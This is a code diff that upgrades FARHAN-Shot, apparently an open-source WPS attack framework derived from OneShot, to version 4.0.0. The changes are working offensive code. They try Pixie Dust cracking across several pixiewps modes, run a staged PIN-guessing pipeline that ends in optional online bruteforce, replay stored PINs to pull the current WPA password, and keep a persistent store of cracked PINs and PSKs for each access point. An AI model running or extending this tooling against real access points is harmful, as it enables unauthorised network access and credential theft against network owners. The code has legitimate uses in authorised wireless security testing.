@@ -1,8 +1,9 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-FARHAN-Shot v3.5.0 -- Advanced WPS Penetration Testing Framework
+FARHAN-Shot v4.0.0 -- Advanced WPS Penetration Testing Framework
 Author  : Gtajisan (FARHAN-MUH-TASIM)
+Features: multi-mode Pixie Dust, PIN pull pipeline, key pull, token store
 GitHub  : https://github.com/Gtajisan/FARHAN-Shot
 Based on: OneShot 0.0.2 (c) 2017 rofl0r
 OSE features from OneShot-Extended (c) chickendrop89
@@ -82,7 +83,7 @@ FS_HIDE_PIN      = False
 FS_HIDE_PASSWORD = False
 FS_HIDE_MAC      = False
 
-__version__ = '3.5.0'
+__version__ = '4.0.0'
 
 def _channel_band_from_frequency(freq: int) -> Tuple[int, str]:
     """Map a Wi-Fi center frequency in MHz to its channel and band."""
@@ -999,6 +1000,48 @@ def _chipset_mode_hint(bssid: str) -> Optional[int]:
     return _CHIPSET_MODE.get(bssid.replace(':', '').upper()[:6])
 
 
+# -- Pixiewps mode table (pixiewps 1.4+ supports --mode 1..5) --------------------
+# 1 RT            Ralink / MediaTek reference RNG
+# 2 ECOS_SIMPLE   eCos "simple" PRNG (many Broadcom/Realtek OEM firmwares)
+# 3 RTL819x       Realtek RTL819x (also recovers WPA-PSK with --m5/--m7-enc)
+# 4 ECOS_SIMPLEST eCos "simplest" PRNG
+# 5 ECOS_KNUTH    eCos Knuth PRNG
+_MLABELS = {
+    1: 'RT (Ralink/MediaTek)',
+    2: 'eCos simple',
+    3: 'RTL819x (Realtek)',
+    4: 'eCos simplest',
+    5: 'eCos Knuth',
+}
+
+# Preferred first mode per chipset hint, before falling back to 1..5.
+_CHIPSET_MODE_ORDER = {
+    1: [1, 2, 3, 4, 5],      # Ralink / MediaTek
+    2: [2, 1, 3, 4, 5],      # Broadcom
+    3: [3, 2, 1, 4, 5],      # Realtek
+    4: [3, 1, 2, 4, 5],      # Atheros / Qualcomm
+    5: [3, 5, 2, 1, 4],      # D-Link / Realtek v2
+}
+
+
+def _ordered_modes(bssid: str) -> List[int]:
+    """Return the pixiewps mode order to try for this BSSID.
+
+    The chipset hint from the OUI table picks the most likely mode first;
+    every other supported mode is appended as a fallback so an AP with an
+    unknown / mislabelled OUI is still covered.
+    """
+    hint = _chipset_mode_hint(bssid or '')
+    if hint in _CHIPSET_MODE_ORDER:
+        order = list(_CHIPSET_MODE_ORDER[hint])
+    else:
+        order = [1, 2, 3, 4, 5]
+    for m in (1, 2, 3, 4, 5):
+        if m not in order:
+            order.append(m)
+    return order
+
+
 def _check_pixiewps() -> Optional[str]:
     try:
         r = subprocess.run(
@@ -1563,6 +1606,118 @@ def _auto_smart_attack(companion, bssid: str, ssid: str = '', args=None) -> bool
     return _bf_ok
 
 
+def _key_pull_attack(companion, bssid: str, ssid: str = '', args=None) -> bool:
+    """Key pull: use a known PIN (-p) or a stored credential token to
+    authenticate with WPS and retrieve the current WPA PSK."""
+    out_file = getattr(args, 'output', None) if args else None
+    freq     = getattr(args, '_freq_mhz', 0) or 0
+    pin      = getattr(args, 'pin', None) if args else None
+    source   = 'key-pull'
+    if pin is None and getattr(companion, 'token_store', None) is not None:
+        tok = companion.token_store.get(bssid)
+        if tok:
+            pin = tok.get('pin')
+            source = 'token'
+    if pin is None:
+        print(f'{err} --key-pull needs a PIN (-p <pin>) or a stored credential token.')
+        return False
+    print(f'\n{info} [KEY-PULL] Using PIN {pin} to pull the WPA PSK for {bssid}')
+    res = companion.single_connection(
+        bssid=bssid, ssid=ssid, pin=pin, pixiemode=False,
+        output_file=out_file, freq_mhz=freq, source=source)
+    return bool(res) and isinstance(res, dict)
+
+
+def _pin_pull_attack(companion, bssid: str, ssid: str = '', args=None) -> bool:
+    """Staged PIN pull pipeline.
+
+    Stage 0  credential token replay (stored PIN -> pull current PSK)
+    Stage 1  PIN database + SSID hints + vendor PIN prediction algorithms
+    Stage 2  Pixie Dust (multi-mode, chipset-hinted mode order)
+    Stage 3  Null PIN (00000000) / empty PIN
+    Stage 4  WPS Push-Button Connect
+    Stage 5  Online bruteforce (only when -B / --bruteforce is also given)
+    """
+    out_file = getattr(args, 'output', None) if args else None
+    delay    = (args.delay or 0) if args else 0
+    pxcmd    = getattr(args, 'show_pixie_cmd', False) if args else False
+    pxforce  = getattr(args, 'pixie_force', False) if args else False
+    freq     = getattr(args, '_freq_mhz', 0) or 0
+    do_brute = bool(getattr(args, 'bruteforce', False)) if args else False
+    total    = 6 if do_brute else 5
+
+    def _hit(res):
+        return bool(res) and isinstance(res, dict)
+
+    def _banner(n, label):
+        print(f'\n{info} [PIN-PULL {n}/{total}] {label}')
+
+    # -- Stage 0: credential token replay ---------------------------------
+    if getattr(companion, 'token_store', None) is not None:
+        tok = companion.token_store.get(bssid)
+        if tok and tok.get('pin') not in (None, ''):
+            _banner(0, f'Credential token replay -- stored PIN {tok.get("pin")}')
+            res = companion.single_connection(
+                bssid=bssid, ssid=ssid, pin=tok['pin'], pixiemode=False,
+                output_file=out_file, freq_mhz=freq, source='token')
+            if _hit(res):
+                return True
+            print(f'{warn} Stored token PIN was rejected -- running full PIN pull')
+
+    # -- Stage 1: PIN database + SSID hints + vendor algorithms -----------
+    try:
+        _ve  = WPSVulnEngine()
+        _vr  = _ve.score(bssid, ssid=ssid)
+        candidates = [p for p in _vr.suggested_pins if p != '']
+    except Exception:
+        candidates = []
+    _banner(1, f'PIN database + vendor PIN prediction ({len(candidates)} candidate(s))')
+    for p in candidates:
+        res = companion.single_connection(
+            bssid=bssid, ssid=ssid, pin=p, pixiemode=False,
+            output_file=out_file, freq_mhz=freq, source='pin-prediction')
+        if _hit(res):
+            return True
+        if delay:
+            time.sleep(delay)
+
+    # -- Stage 2: Pixie Dust (multi-mode) ---------------------------------
+    _banner(2, 'Pixie Dust (multi-mode, chipset-hinted order)…')
+    res = companion.single_connection(
+        bssid=bssid, ssid=ssid, pixiemode=True, showpixiecmd=pxcmd,
+        pixieforce=pxforce, output_file=out_file, freq_mhz=freq)
+    if _hit(res):
+        return True
+
+    # -- Stage 3: null PIN / empty PIN -------------------------------------
+    _banner(3, 'Null PIN (00000000) / empty PIN…')
+    null_pins = ['00000000']
+    if args and getattr(args, 'empty_pin', False):
+        null_pins.append('')
+    for p in null_pins:
+        res = companion.single_connection(
+            bssid=bssid, ssid=ssid, pin=p, pixiemode=False,
+            output_file=out_file, freq_mhz=freq, source='null-pin')
+        if _hit(res):
+            return True
+
+    # -- Stage 4: PBC ------------------------------------------------------
+    _banner(4, 'WPS Push-Button Connect…')
+    res = companion.single_connection(
+        pbc_mode=True, output_file=out_file, freq_mhz=freq, source='pbc')
+    if _hit(res):
+        return True
+
+    # -- Stage 5: optional bruteforce --------------------------------------
+    if do_brute:
+        _banner(5, 'Online PIN bruteforce (split-key)…')
+        companion.smart_bruteforce(bssid, delay=delay)
+        return companion.connection_status.status == 'GOT_PSK'
+
+    print(f'{warn} PIN pull finished without success on {bssid}.')
+    return False
+
+
 def isAndroid():
     return bool(hasattr(sys, 'getandroidapilevel'))
 
@@ -2040,11 +2195,21 @@ class WPSpin:
 
     def getList(self, mac, get_static=True):
         # ⚡ Bolt: Instantiate NetworkAddress once outside the loop
-        mac_obj = NetworkAddress(mac) if not isinstance(mac, NetworkAddress) else mac
+        mac_str = mac.string if isinstance(mac, NetworkAddress) else mac
+        mac_obj = mac if isinstance(mac, NetworkAddress) else NetworkAddress(mac)
+        # Load MAC-prefix static PINs from assets/pins.csv (cached on first use)
+        pins_csv = os.path.join(os.path.dirname(os.path.realpath(__file__)),
+                                'assets', 'pins.csv')
+        self.append_from_pin_csv(pins_csv, mac_str)
         res = []
         seen = set()
         for ID, algo in self.algos.items():
             if algo['mode'] == self.ALGO_STATIC_DB:
+                # Database-backed static PINs (pins.csv) -- included in --all-pins
+                for static_pin in self.algos['pinGeneric']['static']:
+                    if static_pin and static_pin not in seen:
+                        seen.add(static_pin)
+                        res.append(static_pin)
                 continue
             if algo['mode'] == self.ALGO_STATIC and not get_static:
                 continue
@@ -2052,6 +2217,7 @@ class WPSpin:
             if p and p not in seen:
                 seen.add(p)
                 res.append(p)
+        self.algos['pinGeneric']['static'].clear()
         return res
 
     def getSuggested(self, mac):
@@ -3551,6 +3717,7 @@ class WPSVulnEngine:
 
         # -- Brute-force / PIN-derivation score ----------------------------
         suggested     = self._gen._suggest(bssid)
+        _db_pins      = list(self._gen.algos['pinGeneric']['static'])
         self._gen.algos['pinGeneric']['static'].clear()
         has_specific  = bool(suggested) and not set(suggested).issubset(
             self._GENERIC_ALGO_IDS)
@@ -3595,7 +3762,7 @@ class WPSVulnEngine:
         attack_type = 'PD' if pd_score >= bf_score else 'BF'
 
         # -- Confidence-ordered PIN list ------------------------------------
-        pins = self._ordered_pins(bssid, ssid_hints, suggested)
+        pins = self._ordered_pins(bssid, ssid_hints, suggested, _db_pins)
 
         return _VulnResult(
             pd_score=pd_score,
@@ -3607,7 +3774,8 @@ class WPSVulnEngine:
         )
 
     def _ordered_pins(self, bssid: str, ssid_hints: List[str],
-                      suggested_ids: List[str]) -> List[str]:
+                      suggested_ids: List[str],
+                      db_pins: List[str] = None) -> List[str]:
         """Return deduplicated, confidence-ordered WPS PIN candidates."""
         seen:   set       = set()
         result: List[str] = []
@@ -3635,6 +3803,10 @@ class WPSVulnEngine:
         for p in ssid_hints:
             _add(p)
 
+        # 2b. MAC-prefix entries from assets/pins.csv (known default PINs)
+        for p in (db_pins or []):
+            _add(p)
+
         # 3. OUI-specific static PINs
         for aid in suggested_ids:
             if self._gen.algos.get(aid, {}).get('mode') == self._gen.ALGO_STATIC:
@@ -3658,8 +3830,10 @@ class WPSVulnEngine:
             except Exception:
                 pass
 
-        # 6. Empty PIN sentinel (always last)
-        _add('')
+        # 6. Empty PIN sentinel (always last -- must survive the falsy check)
+        if '' not in seen:
+            seen.add('')
+            result.append('')
         return result
 
 
@@ -4141,10 +4315,18 @@ def get_hex(line):
     wpa_supplicant builds don't silently drop critical fields.
     """
     try:
+        # Primary: "name - hexdump(len=N): AA BB CC ..." -- take everything
+        # after the length marker.  This avoids rfind(':') being confused by
+        # colon-separated byte dumps (AA:BB:CC...) that contain more colons.
+        m = re.search(r'hexdump\(len=\d+\):\s*([0-9A-Fa-f:\s-]+)', line)
+        if m:
+            hexdata = re.sub(r'[^0-9A-Fa-f]', '', m.group(1)).upper()
+            if hexdata and len(hexdata) % 2 == 0:
+                return hexdata
         idx = line.rfind(':')
         if idx != -1:
-            hexdata = line[idx + 1:].replace(' ', '').upper()
-            if hexdata and all(c in '0123456789ABCDEF' for c in hexdata) and len(hexdata) >= 8:
+            hexdata = re.sub(r'[^0-9A-Fa-f]', '', line[idx + 1:]).upper()
+            if hexdata and len(hexdata) % 2 == 0 and len(hexdata) >= 8:
                 return hexdata
         # Fallback: regex scan -- find the longest run of hex pairs in the line.
         # This handles compact ("AABBCC...") and colon-separated ("AA:BB:CC") formats.
@@ -4277,6 +4459,10 @@ class PixiewpsData:
             parts += ['--authkey', self.authkey]
         if self.e_nonce:
             parts += ['--e-nonce', self.e_nonce]
+        if self.r_nonce:
+            parts += ['--r-nonce', self.r_nonce]
+        if self.e_bssid:
+            parts += ['--e-bssid', self.e_bssid]
         if mode is not None:
             parts += ['--mode', str(mode)]
         if full_range:
@@ -4407,6 +4593,129 @@ class BruteforceStatus:
         self.__init__()
 
 
+# -- Credential token store --------------------------------------------------------
+class CredentialTokenStore:
+    """Persistent WPS credential tokens (PIN + WPA PSK) keyed by BSSID.
+
+    Every successful crack writes a token so the same AP can be reused
+    instantly later -- the stored PIN is replayed to pull the current WPA PSK
+    (key pull) without repeating Pixie Dust or bruteforce.
+    """
+
+    def __init__(self, path: str = None):
+        home = str(pathlib.Path.home())
+        self.dir = os.path.join(home, '.FARHAN-Shot', 'tokens')
+        try:
+            os.makedirs(self.dir, exist_ok=True)
+        except OSError:
+            pass
+        self.path = path or os.path.join(self.dir, 'tokens.json')
+        self._data: Dict[str, dict] = {}
+        self.load()
+
+    @staticmethod
+    def _key(bssid: str) -> str:
+        return (bssid or '').replace(':', '').replace('-', '').upper()
+
+    def load(self) -> Dict[str, dict]:
+        try:
+            with open(self.path, 'r', encoding='utf-8') as f:
+                data = json.load(f)
+            if isinstance(data, dict):
+                self._data = data
+            elif isinstance(data, list):
+                self._data = {self._key(t.get('bssid', '')): t
+                              for t in data if isinstance(t, dict)}
+        except (OSError, ValueError):
+            self._data = {}
+        return self._data
+
+    def save(self) -> bool:
+        try:
+            with open(self.path, 'w', encoding='utf-8') as f:
+                json.dump(self._data, f, indent=2, ensure_ascii=False)
+            try:
+                os.chmod(self.path, 0o600)
+            except OSError:
+                pass
+            return True
+        except OSError:
+            return False
+
+    def add(self, bssid, pin='', psk='', ssid='', source='unknown', extra=None):
+        key = self._key(bssid)
+        if not key:
+            return None
+        old = self._data.get(key, {})
+        tok = {
+            'bssid': bssid,
+            'ssid': ssid or old.get('ssid', ''),
+            'pin': pin if pin not in (None, '') else old.get('pin', ''),
+            'psk': psk or old.get('psk', ''),
+            'source': source or 'unknown',
+            'updated': datetime.now().strftime('%Y-%m-%d %H:%M:%S'),
+        }
+        if extra:
+            tok.update(extra)
+        self._data[key] = tok
+        self.save()
+        return tok
+
+    def get(self, bssid) -> Optional[dict]:
+        return self._data.get(self._key(bssid))
+
+    def remove(self, bssid) -> bool:
+        key = self._key(bssid)
+        if key in self._data:
+            del self._data[key]
+            self.save()
+            return True
+        return False
+
+    def all(self) -> List[dict]:
+        return list(self._data.values())
+
+    def export_to(self, path: str) -> int:
+        toks = self.all()
+        with open(path, 'w', encoding='utf-8') as f:
+            json.dump(toks, f, indent=2, ensure_ascii=False)
+        return len(toks)
+
+    def import_from(self, path: str) -> int:
+        with open(path, 'r', encoding='utf-8') as f:
+            data = json.load(f)
+        items = data if isinstance(data, list) else (
+            list(data.values()) if isinstance(data, dict) else [])
+        n = 0
+        for tok in items:
+            if not isinstance(tok, dict):
+                continue
+            key = self._key(tok.get('bssid', ''))
+            if key:
+                self._data[key] = tok
+                n += 1
+        if n:
+            self.save()
+        return n
+
+    def format_table(self) -> str:
+        rows = self.all()
+        if not rows:
+            return f'{info} No credential tokens stored.'
+        lines = ['{:<18} {:<10} {:<28} {:<20} {}'.format(
+            'BSSID', 'PIN', 'PSK', 'SSID', 'SOURCE')]
+        lines.append('-' * 96)
+        for t in rows:
+            lines.append('{:<18} {:<10} {:<28} {:<20} {}'.format(
+                t.get('bssid', ''),
+                t.get('pin', '') or '-',
+                (t.get('psk', '') or '-')[:28],
+                (t.get('ssid', '') or '-')[:20],
+                t.get('source', ''),
+            ))
+        return "\n".join(lines)
+
+
 # -- Main application class -------------------------------------------------------
 class Companion:
     """Main application class -- wraps wpa_supplicant and orchestrates attacks."""
@@ -4474,6 +4783,8 @@ class Companion:
 
         self._vuln_list_file = self.advanced_options.get('vuln_list_file', None)
         self._save_ap        = self.advanced_options.get('save_ap', False)
+        self.token_store     = self.advanced_options.get('token_store', None)
+        self.pixie_mode      = self.advanced_options.get('pixie_mode', None)
 
         atexit.register(self.cleanup)
 
@@ -4627,6 +4938,11 @@ class Companion:
                         self.connection_status.last_m_message = n
                         self.connection_status.m_message_time = time.time()
                         print(info + ' Sending WPS Message M{}…'.format(n))
+                        # wpa_supplicant is the Registrar: it only builds M6
+                        # after the AP (Enrollee) proved knowledge of the
+                        # first half of the PIN in M5 (E-SNonce1 validated).
+                        if n == 6:
+                            print(f'{ok} The first half of the PIN is valid')
                 except (IndexError, ValueError, AttributeError):
                     pass
             elif 'Received M' in line:
@@ -4638,10 +4954,19 @@ class Companion:
                         self.connection_status.last_m_message = n
                         self.connection_status.m_message_time = time.time()
                         print(info + ' Received WPS Message M{}'.format(n))
-                        if n == 5:
-                            print(f'{ok} The first half of the PIN is valid')
                 except (IndexError, ValueError, AttributeError):
                     pass
+            elif 'Building Message WSC_NACK' in line:
+                # Registrar role: wpa_supplicant rejects the PIN itself and
+                # builds WSC_NACK.  Treat it the same as a received NACK so
+                # the attempt ends immediately instead of waiting for timeout.
+                if self.connection_status.status != 'GOT_PSK':
+                    self.connection_status.status = 'WSC_NACK'
+                if pixiemode:
+                    print(f'{info} WSC NACK sent (Pixie Dust: crypto data captured — this is normal)')
+                else:
+                    print(f'{info} WSC NACK sent')
+                    print(f'{err} Error: wrong PIN code')
             elif 'Received WSC_NACK' in line:
                 # Guard: never overwrite a GOT_PSK status -- the AP can
                 # occasionally send a late NACK that races with the Network Key
@@ -4664,6 +4989,10 @@ class Companion:
                         print(p_status + ' E-Nonce: {}'.format(val))
                 elif val and pixiemode:
                     print(f'{warn} E-Nonce parse failed ({len(val)//2}/16 bytes)')
+            # wpa_supplicant runs as the WPS Registrar here (WPS_REG), so
+            # "DH own Public Key" is the Registrar key (PKR) and
+            # "DH peer Public Key" is the AP / Enrollee key (PKE).
+            # pixiewps hashes E-Hash1 as HMAC(E-S1 || PSK1 || PKE || PKR).
             elif ('DH own Public Key' in line or 'Registrar Public Key' in line or
                   'Own Public Key' in line or 'PKr' in line):
                 val = get_hex(line)
@@ -4716,6 +5045,20 @@ class Companion:
                     self.pixie_creds.r_nonce = val
                     if pixiemode:
                         print(p_status + ' R-Nonce  : {}'.format(val))
+            # Registrar role: wpa_supplicant decrypts M5/M7 and prints the
+            # decrypted secret nonces as "E-SNonce1" / "E-SNonce2".
+            elif ('E-SNonce1' in line or 'ESnonce1' in line) and 'hexdump' in line:
+                val = get_hex(line)
+                if len(val) == 16 * 2:
+                    self.pixie_creds.e_s1 = val
+                    if pixiemode:
+                        print(p_status + ' E-SNonce1: {}'.format(val))
+            elif ('E-SNonce2' in line or 'ESnonce2' in line) and 'hexdump' in line:
+                val = get_hex(line)
+                if len(val) == 16 * 2:
+                    self.pixie_creds.e_s2 = val
+                    if pixiemode:
+                        print(p_status + ' E-SNonce2: {}'.format(val))
             elif ('E-S1' in line and ('hexdump' in line or 'E-S1:' in line)
                   and 'E-S2' not in line):
                 val = get_hex(line)
@@ -4775,6 +5118,19 @@ class Companion:
             elif ('Version2' in line or 'WPS 2.0' in line or
                   'wps_version_2' in line.lower() or 'version: 0x20' in line.lower()):
                 self.pixie_creds.wps2 = True
+            elif 'WPS: SSID' in line and 'hexdump' in line:
+                # The SSID carried inside the WPS credential (M7/M8) is the
+                # authoritative ESSID -- prefer it over the assoc log parse.
+                val = get_hex(line)
+                if val:
+                    try:
+                        _ssid_txt = bytes.fromhex(val).decode('utf-8', errors='replace')
+                        if _ssid_txt:
+                            self.connection_status.essid = _ssid_txt
+                    except ValueError:
+                        pass
+            elif 'Received Credential' in line:
+                print(f'{info} WPS credential attribute received from AP')
             elif 'Network Key' in line and 'hexdump' in line:
                 self.connection_status.status = 'GOT_PSK'
                 raw_hex = get_hex(line)
@@ -4867,28 +5223,36 @@ class Companion:
 
         return True
 
-    def __runPixiewps(self, showcmd=False, full_range=False):
+    def __runPixiewps(self, showcmd=False, full_range=False, forced_mode=None):
+        """Run pixiewps against the captured Pixie Dust material.
+
+        Tries the chipset-hinted pixiewps mode first and falls back through
+        every other supported mode (1-5).  Auto-retries with --force when
+        pixiewps reports that the AP \"might be vulnerable\".
+
+        Returns the recovered PIN (possibly '' for the <empty> PIN) or None
+        when no PIN could be recovered.
+        """
         print(f"{info} Running Pixiewps…")
         self.pixie_creds.e_bssid = self._current_bssid
 
         def _extract_pin(stdout: str):
-            """Extract WPS PIN from pixiewps stdout across all known output formats."""
+            """Extract WPS PIN from pixiewps stdout. '' means <empty>, None = fail."""
             for ln in stdout.splitlines():
                 sl = ln.lower()
                 if 'pin' not in sl or ':' not in ln:
                     continue
-                _fail = ('not found', 'no pin', 'failed', 'unable', 'error')
-                if any(p in sl for p in _fail):
+                if any(p in sl for p in ('not found', 'no pin', 'failed', 'unable', 'error')):
                     continue
-                if ('[+]' in ln or '[*]' in ln) and 'wps pin' in sl:
-                    candidate = ln.split(':')[-1].strip()
-                elif 'wps pin' in sl or 'pin found' in sl or 'pin:' in sl:
-                    candidate = ln.split(':')[-1].strip()
-                else:
+                if not ('wps pin' in sl or 'pin found' in sl
+                        or re.search(r'\bpin\s*:', sl)):
                     continue
-                candidate = re.split(r'[\s\-\(#]', candidate)[0].strip()
-                if candidate.lower() in ('<empty>', '', 'none', 'not found', 'n/a'):
-                    return "''"
+                candidate = ln.split(':', 1)[1].strip().strip('"\'')
+                if candidate.lower().startswith('<empty>'):
+                    return ''
+                candidate = re.split(r'[\s\-(#]', candidate)[0].strip().strip('"\'')
+                if candidate.lower() in ('', 'none', 'n/a', 'not', 'null'):
+                    continue
                 if re.match(r'^\d{4}$', candidate):
                     return candidate
                 if re.match(r'^\d{7}$', candidate):
@@ -4903,52 +5267,64 @@ class Companion:
                     return raw[:7] + str(WPSpin.checksum(int(raw[:7])))
             return None
 
-        def _run_silent(cmd):
-            """Run pixiewps silently; return (stdout, might_vulnerable)."""
-            r = subprocess.run(cmd, stdout=subprocess.PIPE,
-                               stderr=subprocess.STDOUT, encoding='utf-8', errors='replace')
+        def _extract_psk(stdout: str):
+            """Extract WPA-PSK when pixiewps prints one (mode 3 / --m5-enc/--m7-enc)."""
+            for ln in stdout.splitlines():
+                sl = ln.lower()
+                if ('wpa-psk' in sl or 'wpa psk' in sl) and ':' in ln:
+                    if any(p in sl for p in ('not found', 'failed', 'unable', 'error')):
+                        continue
+                    cand = ln.split(':', 1)[1].strip().strip('"\' ')
+                    if cand:
+                        return cand
+            return None
+
+        def _run(cmd):
+            if showcmd:
+                print(f'{info} $ {" ".join(cmd)}')
+            return subprocess.run(cmd, stdout=subprocess.PIPE,
+                                  stderr=subprocess.STDOUT,
+                                  encoding='utf-8', errors='replace')
+
+        def _try(cmd):
+            r = _run(cmd)
+            if r.returncode < 0 or r.returncode == 139:
+                print(f'{err} {_process_failure_message("pixiewps", r.returncode)}')
+                return None, False
+            print(r.stdout)
+            pin = _extract_pin(r.stdout)
+            if pin is not None:
+                psk = _extract_psk(r.stdout)
+                if psk:
+                    self.connection_status.wpa_psk = psk
+                    print(f'{ok} WPA-PSK recovered directly by pixiewps')
+                return pin, False
             sl = r.stdout.lower()
-            might = 'might' in sl and 'vulnerable' in sl
-            return r.stdout, might
+            might = ('might' in sl and 'vulnerable' in sl)
+            return None, might
 
-        cmd = self.pixie_creds.get_pixie_cmd(full_range)
-        if showcmd:
-            print(' '.join(cmd))
-        r = subprocess.run(cmd, stdout=subprocess.PIPE,
-                           stderr=sys.stdout, encoding='utf-8', errors='replace')
-        if r.returncode < 0 or r.returncode == 139:
-            print(f'{err} {_process_failure_message("pixiewps", r.returncode)}')
-            return False
-        print(r.stdout)
-        pin = _extract_pin(r.stdout)
-        if pin:
-            return pin
+        modes = [forced_mode] if forced_mode else _ordered_modes(self._current_bssid)
+        force = bool(full_range)
 
-        # Detect "might be vulnerable" — AP needs --force (brute-force wider seed range).
-        # Auto-retry once with --force so the user doesn't have to know about this flag.
-        stdout_lower = r.stdout.lower()
-        might_vulnerable = ('might' in stdout_lower and 'vulnerable' in stdout_lower)
-        if might_vulnerable and not full_range:
-            print(f'{warn} AP /might be/ vulnerable — auto-retrying Pixiewps with --force …')
-            force_cmd = self.pixie_creds.get_pixie_cmd(full_range=True)
-            print(f'{info} {" ".join(force_cmd)}')
-            r2 = subprocess.run(force_cmd, stdout=subprocess.PIPE,
-                                stderr=sys.stdout, encoding='utf-8', errors='replace')
-            if r2.returncode < 0 or r2.returncode == 139:
-                print(f'{err} {_process_failure_message("pixiewps", r2.returncode)}')
-                return False
-            print(r2.stdout)
-            pin = _extract_pin(r2.stdout)
-            if pin:
+        for m in modes:
+            print(f'{info} pixiewps mode {m} -- {_MLABELS.get(m, "auto")}')
+            cmd = self.pixie_creds.get_pixie_cmd(full_range=force, mode=m)
+            pin, might = _try(cmd)
+            if pin is not None:
                 return pin
-            # Still no PIN — give the user the exact command to retry manually with fresh data
-            print(f'{warn} Pixiewps could not crack the PIN even with --force.')
-            print(f'{info} The AP\'s nonces may have changed. Re-run -K to collect fresh'
-                  f' handshake data, then try again.')
-            print(f'{info} Manual retry command (paste after fresh data collection):')
-            print(f'    {force_cmd}')
+            if might and not force:
+                print(f'{warn} AP /might be/ vulnerable -- retrying mode {m} with --force …')
+                fcmd = self.pixie_creds.get_pixie_cmd(full_range=True, mode=m)
+                pin, _ = _try(fcmd)
+                if pin is not None:
+                    return pin
 
-        return False
+        print(f'{warn} Pixiewps could not crack the PIN in any mode.')
+        print(f'{info} The AP\'s nonces may have changed. Re-run -K to collect fresh '
+              f'handshake data, then try again.')
+        print(f'{info} Manual retry command:')
+        print('    ' + ' '.join(self.pixie_creds.get_pixie_cmd(full_range=True, mode=modes[0])))
+        return None
 
     def __credentialPrint(self, wps_pin=None, wpa_psk=None, essid=None, bssid=None,
                           output_file=None):
@@ -5251,18 +5627,28 @@ class Companion:
 
     def single_connection(self, bssid=None, ssid=None, pin=None, pixiemode=False,
                           pbc_mode=False, showpixiecmd=False, pixieforce=False,
-                          store_pin_on_fail=False, output_file=None, freq_mhz=None):
-        if not pin:
+                          store_pin_on_fail=False, output_file=None, freq_mhz=None,
+                          source='attack'):
+        if pin is None:
             if pixiemode:
                 try:
                     filename = self.pixiewps_dir + '{}.run'.format(
                         bssid.replace(':', '').upper())
                     with open(filename, 'r') as file:
                         t_pin = file.readline().strip()
-                        if input(f'[?] Use previously calculated PIN {t_pin}? [n/Y] ').lower() != 'n':
-                            pin = t_pin
-                        else:
-                            raise FileNotFoundError
+                    use_cached = bool(t_pin)
+                    if use_cached and sys.stdin.isatty():
+                        try:
+                            use_cached = input(
+                                f'[?] Use previously calculated PIN {t_pin}? [n/Y]'
+                            ).lower() != 'n'
+                        except EOFError:
+                            use_cached = True
+                    if use_cached and t_pin:
+                        pin = t_pin
+                        print(f'{info} Using cached PIN {t_pin} for {bssid}')
+                    else:
+                        raise FileNotFoundError
                 except FileNotFoundError:
                     pin = self.generator.getLikely(bssid) or '12345670'
             elif not pbc_mode:
@@ -5297,6 +5683,14 @@ class Companion:
             if self.save_result:
                 self.__saveResult(bssid, self.connection_status.essid,
                                   pin, self.connection_status.wpa_psk)
+            if getattr(self, 'token_store', None) is not None:
+                try:
+                    self.token_store.add(
+                        bssid, pin=pin, psk=self.connection_status.wpa_psk,
+                        ssid=self.connection_status.essid, source=source)
+                    print(f'{ok} Credential token stored for {bssid}')
+                except Exception:
+                    pass
             if self._save_ap and not pbc_mode:
                 _sa_essid = self.connection_status.essid
                 _sa_psk   = self.connection_status.wpa_psk
@@ -5318,19 +5712,24 @@ class Companion:
 
         elif pixiemode:
             if self.pixie_creds.partial_ok():
-                pixiedust_pin = self.__runPixiewps(showpixiecmd, pixieforce)
-                if pixiedust_pin:
-                    return self.single_connection(bssid, pin=pixiedust_pin, pixiemode=False,
-                                                  store_pin_on_fail=True,
-                                                  output_file=output_file, freq_mhz=freq_mhz)
+                pixiedust_pin = self.__runPixiewps(
+                    showpixiecmd, pixieforce,
+                    forced_mode=getattr(self, 'pixie_mode', None))
+                if pixiedust_pin is not None:
+                    if pixiedust_pin:
+                        self.__savePin(bssid, pixiedust_pin)
+                    return self.single_connection(
+                        bssid, pin=pixiedust_pin, pixiemode=False,
+                        store_pin_on_fail=True, output_file=output_file,
+                        freq_mhz=freq_mhz, source='pixie')
                 print(f'{warn} Pixie Dust failed — this AP may not be vulnerable, or the')
                 print(f'         nonce data has expired. Re-run with -K to try a fresh session.')
                 return False
             else:
                 missing = []
-                if not self.pixie_creds.pke:     missing.append('PKE (AP public key)')
-                if not self.pixie_creds.pkr:     missing.append('PKR (our public key)')
-                if not self.pixie_creds.e_nonce: missing.append('E-Nonce (AP nonce)')
+                if not self.pixie_creds.pke:     missing.append('PKE (Enrollee/AP public key)')
+                if not self.pixie_creds.pkr:     missing.append('PKR (Registrar public key)')
+                if not self.pixie_creds.e_nonce: missing.append('E-Nonce (Enrollee nonce)')
                 if not self.pixie_creds.authkey: missing.append('AuthKey')
                 if not self.pixie_creds.e_hash1: missing.append('E-Hash1')
                 if not self.pixie_creds.e_hash2: missing.append('E-Hash2')
@@ -5338,8 +5737,8 @@ class Companion:
                 print(f'{err} Pixie Dust data incomplete — missing: {", ".join(missing)}')
                 if last_m < 4:
                     print(f'{warn} Handshake only reached M{last_m}. '
-                          f'E-Hash1/E-Hash2 are sent by the AP in M4 — '
-                          f'the exchange must progress to at least M4 for Pixie Dust to work.')
+                          f'E-Hash1/E-Hash2 arrive in M3 from the AP — '
+                          f'the exchange must reach M4 for a full Pixie Dust data set.')
                     print(f'{info} Possible causes: AP rate-limiting WPS, weak signal, or '
                           f'AP already locked. Try moving closer or waiting before retrying.')
                 else:
@@ -5375,7 +5774,7 @@ class Companion:
             if self.attack_stats['attempts'] % 10 == 0:
                 self.display_attack_progress(pin)
 
-            self.single_connection(bssid, pin)
+            self.single_connection(bssid, pin=pin, source='bruteforce')
 
             if self.connection_status.isFirstHalfValid():
                 print(f'{ok} First half found')
@@ -5443,7 +5842,7 @@ class Companion:
             if self.attack_stats['attempts'] % 10 == 0:
                 self.display_attack_progress(pin)
 
-            self.single_connection(bssid, pin)
+            self.single_connection(bssid, pin=pin, source='bruteforce')
 
             if (self.connection_status.status == 'GOT_PSK'
                     or self.connection_status.last_m_message > 6):
@@ -7597,7 +7996,7 @@ def die(msg):
 
 def usage():
     return """
-FARHAN-Shot v3.5.0 -- Advanced WPS Penetration Testing Framework
+FARHAN-Shot v4.0.0 -- Advanced WPS Penetration Testing Framework
 Based on OneShot 0.0.2 (c) 2017 rofl0r | Enhanced by Gtajisan
 OSE features integrated from OneShot-Extended by chickendrop89
 
@@ -7672,6 +8071,17 @@ Advanced:
